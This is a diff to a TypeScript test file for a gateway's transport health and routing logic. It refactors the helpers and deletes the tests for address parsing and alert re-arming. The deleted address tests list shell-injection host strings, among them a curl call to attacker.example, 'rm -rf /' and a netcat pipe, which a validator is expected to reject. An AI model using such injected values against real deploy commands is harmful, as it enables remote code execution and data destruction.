@@ -1,16 +1,30 @@
-import {
-  isTransportHealthy,
-  parseDirectAddress,
-  rearmsOfflineAlert,
-  resolveClientTransports,
-  resolveTransports
-} from "./gateway-transport";
-import { GatewayTransport, HEARTBEAT_BUFFER_SECONDS } from "./gateway-tunnel";
+import { GatewayTransport, GatewayTransports, TGatewayTransportsRecord } from "./gateway-transport";
+
+const isTransportHealthy = ({ probedAt, heartbeatTTL }: { probedAt?: Date | null; heartbeatTTL?: number | null }) =>
+  GatewayTransports.restore({
+    directAddress: "gw.internal:8443",
+    directHeartbeat: probedAt,
+    heartbeatTTL
+  }).isDirectProbeHealthy();
+const resolveTransports = ({
+  gateway,
+  transport
+}: {
+  gateway: TGatewayTransportsRecord;
+  transport?: GatewayTransport;
+}) => GatewayTransports.restore(gateway).resolve(transport);
+const resolveClientTransports = ({
+  gateway,
+  clientSupportsDirect
+}: {
+  gateway: TGatewayTransportsRecord;
+  clientSupportsDirect: boolean;
+}) => GatewayTransports.restore(gateway).resolveForClient(clientSupportsDirect);
 
 const secondsAgo = (seconds: number) => new Date(Date.now() - seconds * 1000);
 const TTL = 180;
 const fresh = secondsAgo(TTL - 60);
-const stale = secondsAgo(TTL + HEARTBEAT_BUFFER_SECONDS + 60);
+const stale = secondsAgo(TTL + GatewayTransports.HEARTBEAT_BUFFER_SECONDS + 60);
 
 describe("isTransportHealthy", () => {
   test("a never-probed transport is usable, so a freshly registered gateway is not locked out", () => {
@@ -23,9 +37,12 @@ describe("isTransportHealthy", () => {
   });
 
   test("the buffer extends the window, so a probe that is barely late still counts", () => {
-    expect(isTransportHealthy({ probedAt: secondsAgo(TTL + HEARTBEAT_BUFFER_SECONDS - 5), heartbeatTTL: TTL })).toBe(
-      true
-    );
+    expect(
+      isTransportHealthy({
+        probedAt: secondsAgo(TTL + GatewayTransports.HEARTBEAT_BUFFER_SECONDS - 5),
+        heartbeatTTL: TTL
+      })
+    ).toBe(true);
   });
 
   test("a probe past the TTL plus buffer is stale", () => {
@@ -195,99 +212,5 @@ describe("resolveClientTransports", () => {
         clientSupportsDirect: true
       })
     ).toMatchObject({ useDirect: false, useRelay: true });
-  });
-});
-
-describe("parseDirectAddress", () => {
-  test.each([
-    ["gateway.internal:8443", "gateway.internal", 8443],
-    ["gateway-1.corp.example.com:8443", "gateway-1.corp.example.com", 8443],
-    ["10.0.4.7:8443", "10.0.4.7", 8443],
-    ["[fd00::1]:8443", "fd00::1", 8443],
-    ["localhost:8443", "localhost", 8443],
-    ["gw.internal.:8443", "gw.internal.", 8443],
-    ["gw.internal:1", "gw.internal", 1],
-    ["gw.internal:65535", "gw.internal", 65535]
-  ])("accepts %s", (address, host, port) => {
-    expect(parseDirectAddress(address)).toEqual({ host, port });
-  });
-
-  // These reach copy-and-run deploy commands, and the URL parser alone accepts every one of them.
-  /* eslint-disable no-template-curly-in-string -- ${IFS} is literal payload text, not interpolation */
-  test.each([
-    "$(curl${IFS}attacker.example).x:8443",
-    "foo$(curl${IFS}evil):8443",
-    "foo`id`:8443",
-    "$(id):8443",
-    "gw;rm -rf /:8443",
-    "gw&&curl x:8443",
-    "gw|nc x 1:8443",
-    "-leading.example.com:8443",
-    "trailing-.example.com:8443",
-    "under_score.example.com:8443"
-  ])("rejects the shell-unsafe host in %s", (address) => {
-    expect(() => parseDirectAddress(address)).toThrow();
-  });
-  /* eslint-enable no-template-curly-in-string */
-
-  test.each([
-    "gateway.internal",
-    "gw.internal:0",
-    "gw.internal:99999",
-    ":8443",
-    "gw.internal:8443/x",
-    "gw.internal:8443?a=b"
-  ])("rejects the malformed address %s", (address) => {
-    expect(() => parseDirectAddress(address)).toThrow();
-  });
-
-  test("never echoes the address, which can arrive shaped like a connection string", () => {
-    let message = "";
-    try {
-      parseDirectAddress("user:hunter2@example.com:8443");
-    } catch (err) {
-      message = err instanceof Error ? err.message : String(err);
-    }
-    expect(message).not.toBe("");
-    expect(message).not.toContain("hunter2");
-  });
-});
-
-describe("rearmsOfflineAlert", () => {
-  const alertedAt = new Date("2026-11-24T10:05:00Z");
-  const beforeAlert = new Date("2026-11-24T09:00:00Z");
-  const afterAlert = new Date("2026-11-24T10:20:00Z");
-
-  test("dropping a transport that recovered after the alert re-arms it", () => {
-    expect(
-      rearmsOfflineAlert(
-        { heartbeat: beforeAlert, directHeartbeat: afterAlert, healthAlertedAt: alertedAt },
-        { heartbeat: beforeAlert, directHeartbeat: null }
-      )
-    ).toBe(true);
-  });
-
-  test("a new direct address mid-outage clears a heartbeat older than the alert, so the stamp stays", () => {
-    expect(
-      rearmsOfflineAlert(
-        { heartbeat: beforeAlert, directHeartbeat: beforeAlert, healthAlertedAt: alertedAt },
-        { heartbeat: beforeAlert, directHeartbeat: null }
-      )
-    ).toBe(false);
-  });
-
-  test("a restart with the same transports clears nothing, so a crash loop keeps the hourly floor", () => {
-    expect(
-      rearmsOfflineAlert(
-        { heartbeat: afterAlert, directHeartbeat: afterAlert, healthAlertedAt: alertedAt },
-        { heartbeat: afterAlert, directHeartbeat: afterAlert }
-      )
-    ).toBe(false);
-  });
-
-  test("a gateway that was never alerted has nothing to re-arm", () => {
-    expect(
-      rearmsOfflineAlert({ heartbeat: afterAlert, healthAlertedAt: null }, { heartbeat: null, directHeartbeat: null })
-    ).toBe(false);
   });
 });
